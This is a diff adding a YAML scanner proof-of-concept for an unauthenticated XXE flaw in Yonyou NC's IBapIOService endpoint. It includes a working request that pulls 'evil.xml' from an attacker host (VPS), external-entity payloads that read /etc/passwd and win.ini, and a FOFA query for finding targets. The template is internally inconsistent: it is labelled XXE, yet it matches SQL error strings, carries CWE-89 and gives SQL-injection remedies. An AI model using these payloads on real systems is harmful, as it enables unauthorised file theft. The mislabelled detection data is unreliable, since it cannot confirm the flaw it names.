@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-6992'
+Name: 'Y4-5用友-NC-XXE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/uapws/service/nc.itf.bap.service.IBapIOService?xsd=http://VPS/evil.xml'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+      Accept: text/plain, */*; q=0.01
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Y4-5用友-NC-XXE
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EY4-5用友-NC-XXE%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E用友 NC 多处接口存在XML实体注入漏洞，未经身份验证攻击者可通过该漏洞读取系统重要文件（如数据库配置文件、系统配置文件）、数据库配置文件等等，导致网站处于极度不安全状态。%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725973165485243.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Eapp="用友-UFIDA-NC"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /uapws/service/nc.itf.bap.service.IBapIOService?xsd=http://VPS/evil.xml HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+  Connection: close
+  Accept: text/plain, */*; q=0.01
+  Accept-Encoding: gzip
+  %3C/pre%3E
+  %3Cp%3E任意文件读取利用，需要VPS上建立对应操作系统的xml文件，然后开启http服务。xml文件如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ewindows:
+  <?xml version="1.0"?><!DOCTYPE test [<!ENTITY name SYSTEM "file:///c://windows/win.ini">]>
+  <user><username>&name;</username><password>1</password></user>
+  Linux:
+  <?xml version="1.0"?><!DOCTYPE test [<!ENTITY name SYSTEM "file:///etc/passwd">]>
+  <user><username>&name;</username><password>1</password></user>
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-17773）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117773
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725973165485243.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725973166433647.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Y4-5用友-NC-XXE
+    Description: |
+      【语料描述】Y4-5用友-NC-XXE
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EY4-5用友-NC-XXE%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E用友 NC 多处接口存在XML实体注入漏洞，未经身份验证攻击者可通过该漏洞读取系统重要文件（如数据库配置文件、系统配置文件）、数据库配置文件等等，导致网站处于极度不安全状态。%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725973165485243.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Eapp="用友-UFIDA-NC"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /uapws/service/nc.itf.bap.service.IBapIOService?xsd=http://VPS/evil.xml HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+      Connection: close
+      Accept: text/plain, */*; q=0.01
+      Accept-Encoding: gzip
+      %3C/pre%3E
+      %3Cp%3E任意文件读取利用，需要VPS上建立对应操作系统的xml文件，然后开启http服务。xml文件如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ewindows:
+      <?xml version="1.0"?><!DOCTYPE test [<!ENTITY name SYSTEM "file:///c://windows/win.ini">]>
+      <user><username>&name;</username><password>1</password></user>
+      Linux:
+      <?xml version="1.0"?><!DOCTYPE test [<!ENTITY name SYSTEM "file:///etc/passwd">]>
+      <user><username>&name;</username><password>1</password></user>
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-17773）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-17773)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-17773). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
